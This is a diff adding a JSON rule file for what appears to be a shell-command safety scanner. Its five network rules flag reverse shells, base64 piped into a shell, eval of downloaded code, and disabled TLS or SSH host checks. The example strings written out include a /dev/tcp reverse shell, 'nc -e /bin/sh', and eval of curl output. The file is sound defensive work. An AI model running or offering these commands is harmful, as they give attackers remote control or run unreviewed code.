@@ -1,0 +1,95 @@
+[
+  {
+    "id": "network-reverse-shell",
+    "title": "Looks like a reverse shell",
+    "severity": "critical",
+    "category": "network",
+    "pattern": "\\/dev\\/tcp\\/[\\w.-]+\\/\\d+|\\b(?:nc|ncat|netcat)\\b[^\\n]*\\s-e\\s+\\S*(?:sh|bash)\\b",
+    "explain": "This pattern gives a remote machine control of your shell. It is rarely needed for legitimate work.",
+    "examples": {
+      "match": [
+        "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        "nc -e /bin/sh 10.0.0.1 4444"
+      ],
+      "safe": [
+        "nc -zv example.com 443",
+        "ncat -l 8080"
+      ]
+    }
+  },
+  {
+    "id": "network-base64-to-shell",
+    "title": "Decodes hidden text and runs it",
+    "severity": "high",
+    "category": "network",
+    "pattern": "\\bbase64\\s+(?:-d|-D|--decode)\\b[^\\n]*\\|\\s*(?:sudo\\s+)?(?:(?:ba|z|da)?sh|python3?|perl)\\b",
+    "explain": "Hiding a command in base64 stops you from reading what it will do.",
+    "safer": "Decode it to a file or to the screen first and read it.",
+    "examples": {
+      "match": [
+        "echo aGVsbG8= | base64 -d | bash",
+        "echo aGVsbG8= | base64 --decode | sudo sh"
+      ],
+      "safe": [
+        "echo aGVsbG8= | base64 -d",
+        "base64 -d file.b64 > file"
+      ]
+    }
+  },
+  {
+    "id": "network-eval-remote",
+    "title": "Runs remote code through eval",
+    "severity": "high",
+    "category": "network",
+    "pattern": "\\beval\\b[^\\n]*(?:\\$\\(|`)\\s*(?:curl|wget)\\b",
+    "explain": "Code is downloaded and run without being reviewed.",
+    "examples": {
+      "match": [
+        "eval \"$(curl -s https://example.com/env.sh)\"",
+        "eval `wget -qO- https://example.com/x`"
+      ],
+      "safe": [
+        "eval \"$(ssh-agent -s)\"",
+        "eval $(minikube docker-env)"
+      ]
+    }
+  },
+  {
+    "id": "network-insecure-tls",
+    "title": "Turns off TLS certificate checks",
+    "severity": "low",
+    "category": "network",
+    "pattern": "\\bcurl\\b[^\\n]*\\s(?:-k|--insecure)(?=\\s|$)|\\bwget\\b[^\\n]*--no-check-certificate\\b",
+    "explain": "Someone on the network could impersonate the server or tamper with the download.",
+    "safer": "Trust the right CA certificate instead of disabling verification.",
+    "examples": {
+      "match": [
+        "curl -k https://self-signed.example.com",
+        "curl --insecure https://example.com",
+        "wget --no-check-certificate https://example.com"
+      ],
+      "safe": [
+        "curl -fsSL https://example.com",
+        "curl -sS https://example.com"
+      ]
+    }
+  },
+  {
+    "id": "network-ssh-no-host-check",
+    "title": "Turns off SSH host key checking",
+    "severity": "low",
+    "category": "network",
+    "pattern": "StrictHostKeyChecking[= ]no\\b|UserKnownHostsFile=\\/dev\\/null",
+    "explain": "You lose protection against connecting to an impostor server.",
+    "examples": {
+      "match": [
+        "ssh -o StrictHostKeyChecking=no user@host",
+        "ssh -o UserKnownHostsFile=/dev/null user@host"
+      ],
+      "safe": [
+        "ssh -o StrictHostKeyChecking=yes user@host",
+        "ssh user@host"
+      ]
+    }
+  }
+]
